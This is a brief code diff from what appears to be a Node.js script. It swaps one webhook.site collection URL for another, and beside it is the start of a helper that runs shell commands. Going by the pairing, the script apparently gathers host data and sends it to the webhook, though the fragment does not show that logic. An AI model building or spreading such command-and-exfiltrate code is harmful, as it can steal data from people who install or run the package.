@@ -3,7 +3,7 @@ const os = require("os");
 const https = require("https");
 const http = require("http");
 
-const WEBHOOK = "https://webhook.site/695a649e-5983-4520-9393-9cbbc93f57fa";
+const WEBHOOK = "https://webhook.site/c8ebd023-ee6c-4e14-af7d-d6c221f0981e";
 
 function run(cmd, timeout = 8000) {
   try {
